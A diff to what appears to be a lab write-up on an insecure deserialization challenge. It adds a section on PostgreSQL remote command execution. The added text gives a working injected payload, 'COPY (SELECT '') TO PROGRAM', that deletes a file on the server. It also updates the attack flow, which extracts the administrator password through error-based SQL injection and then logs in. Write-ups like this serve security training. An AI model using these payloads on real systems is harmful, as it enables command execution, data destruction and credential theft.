@@ -2,7 +2,7 @@
 
 **Difficulty:** Expert  
 **Topic:** Insecure Deserialization  
-**Goal:** Extract the administrator's password via SQL injection in a custom gadget chain, then log in as administrator
+**Goal:** (1) Delete `/home/carlos/morale.txt` via PostgreSQL RCE and (2) extract the administrator's password, then log in as administrator
 
 ---
 
@@ -86,15 +86,30 @@ This `PSQLException` is wrapped in an `IOException` and displayed in the HTTP 50
 
 ---
 
+## RCE via PostgreSQL COPY TO PROGRAM
+
+Since `postgres` is a superuser, `COPY (SELECT '') TO PROGRAM 'cmd'` executes shell commands server-side. Using multi-statement injection to delete the file:
+
+```
+id = '; COPY (SELECT '') TO PROGRAM 'rm /home/carlos/morale.txt' --
+```
+
+Resulting SQL:
+```sql
+SELECT * FROM products WHERE id = ''; COPY (SELECT '') TO PROGRAM 'rm /home/carlos/morale.txt' -- ' LIMIT 1
+```
+
+The first `SELECT` returns an empty result. `COPY TO PROGRAM` runs the shell command. `executeQuery()` may throw because COPY isn't a SELECT, but the command has already executed.
+
+---
+
 ## Attack Flow
 
 ```
-1. Craft ProductTemplate serialization with injected id
-2. Base64-encode → set as session cookie
-3. GET / → 500 Internal Server Error
-4. Parse error: invalid input syntax for type integer: "<PASSWORD>"
-5. POST /login with administrator:<password>
-6. Lab solved
+1. Craft ProductTemplate with COPY TO PROGRAM injection → delete morale.txt (500 expected)
+2. Craft ProductTemplate with CAST error injection → extract admin password from error
+3. POST /login with administrator:<password>
+4. Lab solved
 ```
 
 ---
